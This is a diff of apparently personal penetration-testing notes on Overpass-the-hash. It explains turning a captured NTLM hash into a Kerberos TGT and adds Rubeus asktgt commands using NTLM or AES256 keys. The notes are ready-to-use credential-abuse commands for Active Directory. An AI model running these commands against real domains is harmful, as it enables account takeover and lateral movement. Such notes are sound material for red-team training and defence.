@@ -1,7 +1,6 @@
-Some notes on Overpass-the-hash
-
-- First step is the same as PTH
-  - Need to obtain NTLM hash for the account you want to compromise
+Involves leveraging a captured NTLM hash to obtain a Kerberos TGT for the user. 
+You don't need to be elevated to request the ticket if you have the hash.
+You leverage the ticket via a pass the ticket attack. 
 
 ## Using Mimikatz:
 
@@ -38,3 +37,14 @@ kinit -t mykeys user@domain
 klist 
 ```
 
+## Using Rubeus
+
+```
+Rubeus.exe asktgt /user:<username> /ntlm:<ntlm hash> /nowrap
+```
+
+If you want a TGT encrypted with AES256:
+
+```
+Rubeus.exe asktgt /user:<username> /aes256:<aes256 hash> /nowrap
+```
